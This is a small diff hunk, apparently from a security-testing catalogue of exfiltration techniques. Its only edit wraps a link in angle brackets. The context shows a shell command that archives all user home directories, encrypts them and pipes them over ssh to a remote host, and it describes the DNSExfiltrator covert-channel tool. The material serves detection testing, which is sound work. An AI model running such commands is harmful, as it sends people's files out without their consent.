@@ -120,7 +120,7 @@ tar czpf - /Users/* | openssl des3 -salt -pass #{password} | ssh #{user_name}@#{
 
 DNSExfiltrator enables the transfer (exfiltration) of a file over a DNS request covert channel. This is basically a data leak testing tool allowing to exfiltrate data over a covert channel.
 !!! Test will fail without a domain under your control with A record and NS record !!!
-See this github page for more details - https://github.com/Arno0x/DNSExfiltrator
+See this github page for more details - <https://github.com/Arno0x/DNSExfiltrator>
 
 **Supported Platforms:** windows
 
